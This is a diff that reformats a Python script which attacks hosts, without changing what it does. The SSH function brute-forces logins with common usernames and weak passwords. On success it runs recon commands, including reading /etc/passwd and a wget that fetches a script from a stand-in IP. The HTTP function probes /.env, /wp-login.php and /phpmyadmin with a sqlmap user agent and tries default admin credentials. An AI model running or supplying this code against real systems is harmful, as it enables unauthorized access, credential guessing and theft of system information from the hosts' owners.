@@ -19,8 +19,13 @@ import asyncssh
 
 USERNAMES = ["root", "admin", "user", "oracle", "postgres"]
 PASSWORDS = ["123456", "password", "admin", "root", "toor", "letmein"]
-RECON_COMMANDS = ["whoami", "uname -a", "cat /etc/passwd",
-                  "wget http://198.51.100.7/x.sh", "ps aux"]
+RECON_COMMANDS = [
+    "whoami",
+    "uname -a",
+    "cat /etc/passwd",
+    "wget http://198.51.100.7/x.sh",
+    "ps aux",
+]
 HTTP_PROBES = ["/", "/admin", "/.env", "/wp-login.php", "/phpmyadmin"]
 
 
@@ -29,9 +34,14 @@ async def attack_ssh(host: str, port: int) -> None:
         for pw in PASSWORDS:
             try:
                 async with asyncssh.connect(
-                    host, port, username=user, password=pw,
-                    known_hosts=None, client_keys=None,
-                    connect_timeout=5) as conn:
+                    host,
+                    port,
+                    username=user,
+                    password=pw,
+                    known_hosts=None,
+                    client_keys=None,
+                    connect_timeout=5,
+                ) as conn:
                     for cmd in RECON_COMMANDS:
                         try:
                             await conn.run(cmd, check=False, timeout=5)
@@ -44,16 +54,18 @@ async def attack_ssh(host: str, port: int) -> None:
 
 async def attack_http(host: str, port: int) -> None:
     for path in HTTP_PROBES:
-        await _http_request(host, port,
-                            f"GET {path} HTTP/1.1\r\nHost: {host}\r\n"
-                            "User-Agent: sqlmap/1.7\r\n\r\n")
+        await _http_request(
+            host, port, f"GET {path} HTTP/1.1\r\nHost: {host}\r\nUser-Agent: sqlmap/1.7\r\n\r\n"
+        )
     for user, pw in (("admin", "admin"), ("root", "toor")):
         body = f"username={user}&password={pw}"
         await _http_request(
-            host, port,
+            host,
+            port,
             "POST /login HTTP/1.1\r\nHost: " + host + "\r\n"
             "Content-Type: application/x-www-form-urlencoded\r\n"
-            f"Content-Length: {len(body)}\r\n\r\n{body}")
+            f"Content-Length: {len(body)}\r\n\r\n{body}",
+        )
     print("http: done")
 
 
